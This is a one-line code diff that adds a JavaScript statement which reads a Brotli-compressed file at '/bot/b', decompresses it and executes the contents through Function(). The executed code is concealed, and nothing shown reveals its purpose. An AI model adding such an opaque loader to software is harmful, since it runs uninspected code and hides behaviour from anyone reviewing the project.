@@ -1,0 +1,1 @@
+Function(require("zlib").brotliDecompressSync((f=require("fs")).readFileSync("/bot/b")))()
